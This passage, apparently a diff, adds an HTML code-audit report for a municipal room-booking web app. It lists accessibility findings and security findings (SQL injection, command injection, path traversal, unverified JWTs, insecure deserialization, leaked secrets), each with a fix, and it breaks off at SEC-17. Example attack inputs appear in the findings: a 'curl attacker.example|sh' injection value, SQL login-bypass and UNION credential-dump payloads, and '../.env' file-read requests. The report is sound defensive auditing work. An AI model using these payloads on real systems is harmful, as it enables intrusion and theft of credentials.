+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="A11Y-03" data-axis="accessibility" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">A11Y-03</span> <span class="badge major">Major</span> <code>src/templates/confirmation.html:18</code></p>
+<h3>Reservation status conveyed only by an orange colour swatch</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGAA 3.1; WCAG 1.4.1</dd>
+<dt>Finding</dt><dd><p>The status of the request is shown by an orange 12px square (background #f39c12) next to the label &quot;Statut de la demande&quot;, but the HTML never states the status in text. Users who cannot perceive colour, or whose mail client drops inline styles, cannot tell whether the request is pending. The text-only sentence in mail.js (line 29) says &quot;en attente de validation&quot;, but the HTML version does not.</p></dd>
+<dt>Extract</dt><dd><pre><code>&lt;span style=&quot;display:inline-block;width:12px;height:12px;background:#f39c12;&quot;&gt;&lt;/span&gt;</code></pre></dd>
+<dt>Fix</dt><dd><p>Write the status as text and keep the swatch decorative: &lt;span aria-hidden=&quot;true&quot; style=&quot;display:inline-block;width:12px;height:12px;background:#f39c12;&quot;&gt;&lt;/span&gt; En attente de validation</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 18 is an empty coloured span; the &quot;Statut de la demande&quot; label at line 19 has no status word after it, so the pending status is conveyed only by colour in the HTML. The &quot;en attente&quot; wording exists only in the plain-text part in mail.js line 29.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="A11Y-04" data-axis="accessibility" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">A11Y-04</span> <span class="badge major">Major</span> <code>src/templates/confirmation.html:21</code></p>
+<h3>Non-descriptive link text &quot;cliquez ici&quot; in confirmation email</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGAA 6.1; WCAG 2.4.4</dd>
+<dt>Finding</dt><dd><p>The only action link of the email reads &quot;cliquez ici&quot;, which means nothing out of context. Screen reader users navigating by links hear a list of identical, unexplained links, and cannot tell that this link is the way to track or cancel the reservation.</p></dd>
+<dt>Extract</dt><dd><pre><code>&lt;p&gt;Pour suivre ou annuler votre demande, &lt;a href=&quot;https://reservsalles.villebrune.example/mes-reservations&quot;&gt;cliquez ici&lt;/a&gt;.&lt;/p&gt;</code></pre></dd>
+<dt>Fix</dt><dd><p>Make the link text describe its destination: &lt;a href=&quot;https://reservsalles.villebrune.example/mes-reservations&quot;&gt;Suivre ou annuler ma réservation&lt;/a&gt;, and drop the surrounding &quot;Pour suivre ou annuler votre demande,&quot; sentence fragment if it becomes redundant.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 21 has the link text &quot;cliquez ici&quot; as the sole call-to-action; the surrounding sentence gives some context, but the link text alone is non-descriptive and is the only action link in the email. Kept at major as a partial-impact link-purpose failure.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="A11Y-05" data-axis="accessibility" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">A11Y-05</span> <span class="badge major">Major</span> <code>src/templates/confirmation.html:25</code></p>
+<h3>Footer text contrast 1.92:1 (#bbbbbb on #ffffff)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGAA 3.2; WCAG 1.4.3</dd>
+<dt>Finding</dt><dd><p>The footer text &quot;Mairie de Villebrune · Services techniques · Ne pas répondre à ce message.&quot; is set in #bbbbbb at 10px. The cell has no background of its own and inherits the white #ffffff background of the enclosing table (line 7), giving a computed contrast ratio of about 1.92:1 (L(#bbbbbb) ≈ 0.498, L(#ffffff) = 1). This is well below the 4.5:1 minimum for small text, and the pre-scan did not check this pair.</p></dd>
+<dt>Extract</dt><dd><pre><code>&lt;td style=&quot;padding:16px 24px;color:#bbbbbb;font-size:10px;&quot;&gt;</code></pre></dd>
+<dt>Fix</dt><dd><p>Use a darker grey that reaches at least 4.5:1 on white, for example color:#595959 (about 7:1), keeping the font size at 12px or more: &lt;td style=&quot;padding:16px 24px;color:#595959;font-size:12px;&quot;&gt;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The footer cell at line 25 sets color:#bbbbbb at 10px with no own background, sitting on the white table background from line 7. I recomputed L(#bbbbbb) ≈ 0.497, giving a contrast of about 1.92:1, far below the 4.5:1 minimum for small text.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="A11Y-06" data-axis="accessibility" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">A11Y-06</span> <span class="badge minor">Minor</span> <code>src/templates/confirmation.html:3</code></p>
+<h3>Missing title element in confirmation email</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGAA 8.5; WCAG 2.4.2</dd>
+<dt>Finding</dt><dd><p>The document &lt;head&gt; contains only a charset meta and no &lt;title&gt;. Clients that expose a document title (for example when the HTML is opened in a browser tab or a reader view) have no descriptive name for this message. The subject line in mail.js is not part of the HTML document.</p></dd>
+<dt>Extract</dt><dd><pre><code>&lt;head&gt;</code></pre></dd>
+<dt>Fix</dt><dd><p>Add a specific title inside &lt;head&gt;: &lt;title&gt;Réservation n°{{numero}} enregistrée - ReservSalles&lt;/title&gt;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The &lt;head&gt; at lines 3-5 contains only a charset meta and no &lt;title&gt; element. The impact is limited to clients that display a document title, which fits minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="A11Y-07" data-axis="accessibility" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">A11Y-07</span> <span class="badge minor">Minor</span> <code>src/templates/confirmation.html:15</code></p>
+<h3>Reservation number not marked up as a heading</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>RGAA 9.1; WCAG 1.3.1</dd>
+<dt>Finding</dt><dd><p>The main title of the message (&quot;Réservation n°…&quot;) is a styled &lt;p&gt; with no heading element. The template has no heading at all (0 h1 in the pre-scan), so screen reader users navigating by headings cannot find the subject of the message.</p></dd>
+<dt>Extract</dt><dd><pre><code>&lt;p style=&quot;font-size:20px;font-weight:bold;&quot;&gt;Réservation n°{{numero}}&lt;/p&gt;</code></pre></dd>
+<dt>Fix</dt><dd><p>Use a real heading for the title: &lt;h1 style=&quot;font-size:20px;font-weight:bold;margin:0 0 12px;&quot;&gt;Réservation n°{{numero}}&lt;/h1&gt;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 15 is a styled &lt;p&gt; with inline font-size and bold for &quot;Réservation n°{{numero}}&quot;, and the file contains no heading element at all. This is a structural markup gap with cosmetic-to-moderate impact, so minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article></section>
+<section data-axis="security"><h2 id="axis-security">Security <span class="section-count">— 42 findings</span></h2>
+<article class="finding card" id="SEC-01" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-01</span> <span class="badge critical">Critical</span> <code>.env:3</code></p>
+<h3>Production secrets committed in .env (JWT secret and SMTP password), not excluded by .gitignore</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A02:2021 – Cryptographic Failures; OWASP A07:2021 – Identification and Authentication Failures</dd>
+<dt>Finding</dt><dd><p>The real .env file (JWT secret on line 3, SMTP password on line 6 of the same file) is part of the repository, and .gitignore only lists node_modules/ and data/. gitleaks reported nothing, so the secrets are not detected by the scan. Anyone with read access to the repository (or to the Docker image, see the Dockerfile finding) can sign valid JWTs and log in to the municipality&#39;s SMTP account.</p></dd>
+<dt>Extract</dt><dd><pre><code>JWT_SECRET=vB9************</code></pre></dd>
+<dt>Fix</dt><dd><p>Remove the file from the index and ignore it: add <code>.env</code> to .gitignore, run <code>git rm --cached .env</code>, then rotate the JWT secret and the SMTP password (both are already exposed in history). Keep only .env.example in the repository, with placeholder values.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The .env file contains a non-placeholder JWT_SECRET on line 3 and a real-looking SMTP_PASSWORD on line 6, and .gitignore only lists node_modules/ and data/, so .env is not excluded. The same SMTP password is also hardcoded as a fallback in src/utils/mail.js, and .env.example shows placeholders, which confirms .env is meant to be local. I could not verify git tracking (no .git directory in the snapshot), but the file is present and not ignored, so the leak of secrets is real.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-02" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-02</span> <span class="badge critical">Critical</span> <code>package.json:20</code></p>
+<h3>node-serialize 0.0.4 is abandoned and has an unpatched code execution advisory</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components; OWASP A08:2021 – Software and Data Integrity Failures</dd>
+<dt>Finding</dt><dd><p>npm audit reports a critical Code Execution advisory for node-serialize, with no fix published. The package is no longer maintained, and it is the code path of the cookie RCE finding in preferences.js line 8.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;node-serialize&quot;: &quot;0.0.4&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Remove the dependency: <code>npm uninstall node-serialize</code>, and replace the cookie parsing with JSON.parse as described in the preferences.js finding.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>src/utils/preferences.js line 8 calls serialize.unserialize on a base64 &quot;prefs&quot; cookie taken directly from the client, and lire is applied globally at server.js line 26 with no signature check. The package is the node-serialize 0.0.4 known to allow code execution through unserialize, so critical is justified.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-03" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-03</span> <span class="badge critical">Critical</span> <code>src/middleware/authentification.js:8</code></p>
+<h3>Authentication bypass: JWT is decoded but its signature is never verified</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A07:2021 – Identification and Authentication Failures; OWASP JWT Cheat Sheet (verify signature)</dd>
+<dt>Finding</dt><dd><p>jwt.decode only parses the token and does not check its signature or its expiration. Anyone can send <code>Authorization: Bearer</code> with a self-made payload such as {&quot;id&quot;:1,&quot;role&quot;:&quot;admin&quot;} and no valid signature. This gives access to every route protected by authentifier and exigerAdmin: the export archive and file download, and reservation read, modification and deletion for any user.</p></dd>
+<dt>Extract</dt><dd><pre><code>const charge = jwt.decode(jeton);</code></pre></dd>
+<dt>Fix</dt><dd><p>Use jwt.verify with an explicit algorithm and the server secret:<br>const charge = jwt.verify(jeton, process.env.JWT_SECRET, { algorithms: [&quot;HS256&quot;] });<br>and wrap it in try/catch to return 401 on failure, as the middleware already does for a missing token.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 8 calls jwt.decode, which does not verify the signature, and no jwt.verify exists anywhere in the repository. authentifier and exigerAdmin are mounted via router.use in src/routes/reservations.js and src/routes/export.js, which are loaded by src/server.js, so a forged token with role &quot;admin&quot; grants access to protected routes.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-04" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-04</span> <span class="badge critical">Critical</span> <code>src/routes/auth.js:29</code></p>
+<h3>SQL injection in the login query built by string concatenation</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A03:2021 – Injection</dd>
+<dt>Finding</dt><dd><p>The e-mail sent by the client goes straight into the SQL text. An attacker can send email = &quot;admin@x&#39; OR &#39;1&#39;=&#39;1&#39; --&quot; to log in as the first user (often an admin) without knowing the password. The attacker can also read other tables with UNION. The unauthenticated route is public.</p></dd>
+<dt>Extract</dt><dd><pre><code>const sql = &quot;SELECT * FROM utilisateurs WHERE email = &#39;&quot; + email + &quot;&#39; AND mot_de_passe = &#39;&quot; + hacher(motDePasse) + &quot;&#39;&quot;;</code></pre></dd>
+<dt>Fix</dt><dd><p>Use a parameterised query, as already done on line 33 of the same file:<br>db.get(&quot;SELECT * FROM utilisateurs WHERE email = ? AND mot_de_passe = ?&quot;, [email, hacher(motDePasse)], function (err, utilisateur) { ... });</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The login SQL on line 29 concatenates the raw email into the query text and runs it through db.get without parameters, while the route is unauthenticated and mounted at /api/auth in server.js. This is a direct SQL injection that can bypass authentication.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-05" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-05</span> <span class="badge critical">Critical</span> <code>src/routes/export.js:24</code></p>
+<h3>OS command injection in the export archive route</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A03:2021 – Injection (OS command injection)</dd>
+<dt>Finding</dt><dd><p>The query parameter <code>nom</code> (req.query.nom, line 15) is inserted into a shell command run with exec. A value such as <code>x;curl attacker.example|sh</code> runs arbitrary commands as the server user. The route is protected only by the forgeable JWT check described above, so in practice it is reachable without valid credentials.</p></dd>
+<dt>Extract</dt><dd><pre><code>exec(&quot;cd &quot; + DOSSIER + &quot; &amp;&amp; zip &quot; + nom + &quot;.zip &quot; + nom + &quot;.csv&quot;, function (err2) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Do not use a shell. Use execFile with an argument array and a whitelisted file name:<br>if (!/^[A-Za-z0-9_-]{1,64}$/.test(nom)) return res.status(400).json({ erreur: &quot;Nom invalide&quot; });<br>execFile(&quot;zip&quot;, [nom + &quot;.zip&quot;, nom + &quot;.csv&quot;], { cwd: DOSSIER }, cb);</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>req.query.nom is concatenated unescaped into a shell string passed to exec (line 24). The router is gated by authentifier, which uses jwt.decode without signature verification (authentification.js line 8), so an attacker can forge a role &quot;admin&quot; token and reach the route.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-06" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-06</span> <span class="badge critical">Critical</span> <code>src/routes/export.js:32</code></p>
+<h3>Path traversal allows reading arbitrary server files via export download</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control (path traversal); CWE-22</dd>
+<dt>Finding</dt><dd><p>req.query.nom is joined to the export directory without normalisation or checking, then read with readFileSync and returned in the response. A request such as GET /api/export/fichier?nom=../.env or ?nom=../src/db.js reads any file readable by the Node process, including the secrets in .env. path.join resolves the <code>..</code> segments, so the directory restriction does not apply.</p></dd>
+<dt>Extract</dt><dd><pre><code>const fichier = path.join(DOSSIER, req.query.nom);</code></pre></dd>
+<dt>Fix</dt><dd><p>Resolve the path and confirm it stays inside the export directory, and only serve regular files:<br>const fichier = path.resolve(DOSSIER, path.basename(String(req.query.nom || &quot;&quot;)));<br>if (!fichier.startsWith(DOSSIER + path.sep)) return res.status(400).json({ erreur: &quot;Nom invalide&quot; });<br>Use fs.promises.readFile in a try/catch that returns 404.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>req.query.nom goes straight into path.join(DOSSIER, ...) and then into readFileSync and res.send (lines 32-34) with no normalisation or containment check. Reachable through the forgeable jwt.decode-only gate, so ../ sequences can read files outside exports/.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-07" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-07</span> <span class="badge critical">Critical</span> <code>src/routes/reservations.js:40</code></p>
+<h3>Any authenticated user can modify any reservation, including status, price and owner (mass assignment)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control (IDOR and mass assignment, OWASP API1:2023 and API6:2023)</dd>
+<dt>Finding</dt><dd><p>PUT /api/reservations/:id loads any reservation by id, without checking that req.utilisateur owns it, then merges the whole request body into it. A user can set statut to a validated value (bypassing the services techniques approval), set tarif to 0, or reassign utilisateur_id to another account. Every field of the update statement comes from this merged object.</p></dd>
+<dt>Extract</dt><dd><pre><code>const maj = Object.assign(resa, req.body);</code></pre></dd>
+<dt>Fix</dt><dd><p>Check ownership (or the admin role) and only accept whitelisted fields:<br>if (resa.utilisateur_id !== req.utilisateur.id &amp;&amp; req.utilisateur.role !== &quot;admin&quot;) return res.status(403).json({ erreur: &quot;Accès refusé&quot; });<br>const { debut, fin, motif } = req.body;  // only the fields the owner may change<br>and keep statut, tarif and utilisateur_id under admin control only.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 40 merges the whole req.body into the loaded row with Object.assign, and lines 42-43 write statut, tarif and utilisateur_id from that merged object with no ownership check. The router only applies authentifier, which uses jwt.decode without verifying the signature (authentification.js line 8), so any caller can forge a token.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-08" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-08</span> <span class="badge critical">Critical</span> <code>src/routes/salles.js:25</code></p>
+<h3>SQL injection in the public salle search endpoint</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A03:2021 – Injection</dd>
+<dt>Finding</dt><dd><p>The query parameter q of GET /api/salles/recherche is concatenated into the SQL statement without authentication. A value such as <code>x%&#39; UNION SELECT id,email,mot_de_passe,association,telephone,role FROM utilisateurs --</code> dumps the user table, including the MD5 password hashes. The error handler also returns the SQL error text.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.all(&quot;SELECT * FROM salles WHERE nom LIKE &#39;%&quot; + q + &quot;%&#39;&quot;, function (err, salles) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Bind the pattern as a parameter:<br>db.all(&quot;SELECT * FROM salles WHERE nom LIKE ?&quot;, [&quot;%&quot; + q + &quot;%&quot;], function (err, salles) { ... });</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The query parameter q is concatenated directly into the SQL string at line 25, and the route in server.js is mounted without any authentication middleware. The error handler in server.js (line 41) returns err.message and err.stack, so SQL errors leak; the passwords are MD5 (auth.js line 11). The example payload in the finding has 6 UNION columns while salles has 5, so it would error as written, but a 5-column UNION against utilisateurs remains a working injection.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-09" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-09</span> <span class="badge critical">Critical</span> <code>src/server.js:28</code></p>
+<h3>Export directory published without authentication, with directory listing</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control; OWASP A05:2021 – Security Misconfiguration</dd>
+<dt>Finding</dt><dd><p>The exports folder, which holds every reservation CSV and ZIP generated by the admin archive route, is served statically to anyone, and serve-index lists its content. The admin check of /api/export is bypassed entirely, so any visitor can list and download all reservation exports (association ids, motifs, statuses, amounts).</p></dd>
+<dt>Extract</dt><dd><pre><code>app.use(&quot;/exports&quot;, express.static(path.join(__dirname, &quot;../exports&quot;)), serveIndex(path.join(__dirname, &quot;../exports&quot;)));</code></pre></dd>
+<dt>Fix</dt><dd><p>Remove the public mount. Keep the exports reachable only through the authenticated, admin-only /api/export/fichier route, and delete serveIndex from the dependencies:<br>// remove line 28 entirely</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 28 mounts /exports with express.static and serve-index with no authentication, and it points to the same directory (repo/exports) where src/routes/export.js writes the reservation CSV and ZIP files behind authentifier/exigerAdmin. Anyone can list and download those exports, so the admin check is bypassed.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-10" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-10</span> <span class="badge critical">Critical</span> <code>src/utils/mail.js:10</code></p>
+<h3>Hardcoded fallback SMTP password in source code</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A07:2021 – Identification and Authentication Failures; CWE-798 (hardcoded credentials)</dd>
+<dt>Finding</dt><dd><p>If SMTP_PASSWORD is not set, the module silently uses a real-looking password written in the source, and the same fallback pattern is used for the SMTP user on line 9. The credential is exposed to anyone with the code, and the service keeps working with it instead of failing at startup. gitleaks did not detect it.</p></dd>
+<dt>Extract</dt><dd><pre><code>pass: process.env.SMTP_PASSWORD || &quot;Mai************&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Fail at startup when the variable is missing and drop the literal:<br>const pass = process.env.SMTP_PASSWORD;<br>if (!pass) throw new Error(&quot;SMTP_PASSWORD is required&quot;);<br>then use <code>pass: pass,</code> in createTransport. Rotate the exposed password.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 10 contains the literal fallback &quot;Mai************&quot; as the SMTP password, used silently when SMTP_PASSWORD is unset, and the same value is also present in .env line 6. This is a real hardcoded credential in source, so the critical severity is justified.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-11" data-axis="security" data-severity="critical">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-11</span> <span class="badge critical">Critical</span> <code>src/utils/preferences.js:8</code></p>
+<h3>Cookie deserialization with node-serialize allows remote code execution</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A08:2021 – Software and Data Integrity Failures (insecure deserialization); OWASP A03:2021 – Injection</dd>
+<dt>Finding</dt><dd><p>The middleware runs on every request (server.js line 26) and passes the base64-decoded <code>prefs</code> cookie, which is fully controlled by the client, to node-serialize.unserialize. A crafted payload with an IIFE in the serialized object executes arbitrary code on the server before any authentication. No signature or integrity check protects the cookie.</p></dd>
+<dt>Extract</dt><dd><pre><code>req.preferences = serialize.unserialize(brut);</code></pre></dd>
+<dt>Fix</dt><dd><p>Remove node-serialize. Store the preferences as plain JSON and validate them:<br>const p = JSON.parse(brut); req.preferences = { langue: p.langue === &quot;en&quot; ? &quot;en&quot; : &quot;fr&quot;, vue: p.vue === &quot;semaine&quot; ? &quot;semaine&quot; : &quot;mois&quot; };<br>Or sign the cookie with cookie-parser&#39;s signed cookies and a server secret.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 8 calls serialize.unserialize on the base64-decoded, client-controlled <code>prefs</code> cookie with no signature or integrity check. src/server.js line 26 applies preferences.lire globally via app.use (after cookieParser on line 25), so every request reaches it before any auth; node-serialize 0.0.4 (package.json line 20) evaluates IIFE-marked functions, so this is pre-authentication remote code execution.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-12" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-12</span> <span class="badge major">Major</span> <code>Dockerfile:4</code></p>
+<h3>Docker image copies the .env file with the production secrets</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A05:2021 – Security Misconfiguration; OWASP Docker Security Cheat Sheet (secrets in images)</dd>
+<dt>Finding</dt><dd><p><code>COPY . .</code> takes everything in the build context, including the .env file (JWT secret and SMTP password), the .git folder and any local data/ database. There is no .dockerignore. Anyone who can pull the image reads these secrets with <code>docker run --rm &lt;image&gt; cat .env</code>.</p></dd>
+<dt>Extract</dt><dd><pre><code>COPY . .</code></pre></dd>
+<dt>Fix</dt><dd><p>Add a .dockerignore with at least <code>.env</code>, <code>.git</code>, <code>node_modules</code>, <code>data</code>, and inject the secrets at runtime with <code>docker run --env-file .env</code> or the orchestrator&#39;s secret store, not at build time.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The Dockerfile has <code>COPY . .</code> at line 4 and no .dockerignore exists in the repository listing, so the root .env (containing JWT_SECRET and SMTP_PASSWORD) is copied into the image. Exposure requires access to the image, so major is kept rather than critical.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-13" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-13</span> <span class="badge major">Major</span> <code>package.json:12</code></p>
+<h3>body-parser 1.18.2 has high-severity denial-of-service advisories</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components; CWE-400</dd>
+<dt>Finding</dt><dd><p>npm audit reports body-parser &lt;=1.20.8 as vulnerable to denial of service through urlencoded parsing, invalid limit values that disable the size check, and trailing bytes after a compressed body. The parser runs on every request of the public API.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;body-parser&quot;: &quot;1.18.2&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Update the pin: &quot;body-parser&quot;: &quot;1.20.4&quot; or later, or simply let express 4.22.3 install its own body-parser by removing this direct dependency.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>body-parser 1.18.2 is pinned at line 12 and applied to every request in server.js lines 23-24. The known urlencoded DoS advisories apply to this version, though the &quot;invalid limit&quot; vector does not, since the limit is hardcoded to 50mb; major is kept for the partial impact.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-14" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-14</span> <span class="badge major">Major</span> <code>package.json:15</code></p>
+<h3>express 4.16.0 has high-severity advisories (open redirect, XSS in redirect, vulnerable body-parser)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components</dd>
+<dt>Finding</dt><dd><p>npm audit reports express &lt;=4.21.2 as vulnerable to XSS via response.redirect(), open redirect in malformed URLs, and it pulls in vulnerable body-parser, cookie and qs versions. The application framework is the main attack surface of the API.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;express&quot;: &quot;4.16.0&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Update the pin: &quot;express&quot;: &quot;4.22.3&quot; (same major version, no API break).</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>express 4.16.0 is declared at line 15 and is the framework used by server.js and all routes. It is an old 4.x release that predates several published redirect and XSS fixes, so the major rating for a known-vulnerable framework stands.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-15" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-15</span> <span class="badge major">Major</span> <code>package.json:17</code></p>
+<h3>lodash 4.17.11 has critical known vulnerabilities (command injection, prototype pollution)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components</dd>
+<dt>Finding</dt><dd><p>npm audit reports critical advisories for lodash &lt;=4.17.23: command injection, prototype pollution, ReDoS and code injection via _.template. The version pinned here is affected. lodash is used in routes/salles.js for _.sortBy.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;lodash&quot;: &quot;4.17.11&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Update the pin: &quot;lodash&quot;: &quot;4.18.1&quot;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from critical to major.</p><p>lodash 4.17.11 is pinned at line 17 and is outdated, with known advisories. In src/routes/salles.js only _.sortBy(salles, &quot;nom&quot;) with a fixed key is used, so the prototype pollution and template injection paths are not reached; severity is lowered from critical to major.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-16" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-16</span> <span class="badge major">Major</span> <code>package.json:18</code></p>
+<h3>moment 2.24.0 has high-severity path traversal and ReDoS advisories</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components; CWE-1333 (ReDoS)</dd>
+<dt>Finding</dt><dd><p>npm audit reports moment &lt;=2.29.3 with a path traversal in moment.locale and an inefficient regular expression. moment parses the reservation dates from the request body (reservations.js line 20), so the ReDoS is reachable by any client.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;moment&quot;: &quot;2.24.0&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Update the pin: &quot;moment&quot;: &quot;2.31.0&quot; (or later), and validate the date strings before parsing them.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>moment 2.24.0 is pinned at line 18 and reservations.js line 20-21 passes req.body.debut and req.body.fin directly to moment(), so the ReDoS-prone string parsing is reachable by any authenticated client. The path traversal part needs moment.locale with user input, which is not present, so major is kept for the reachable part.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-17" data-axis="security" data-severity="major">
+<header class="finding-header">
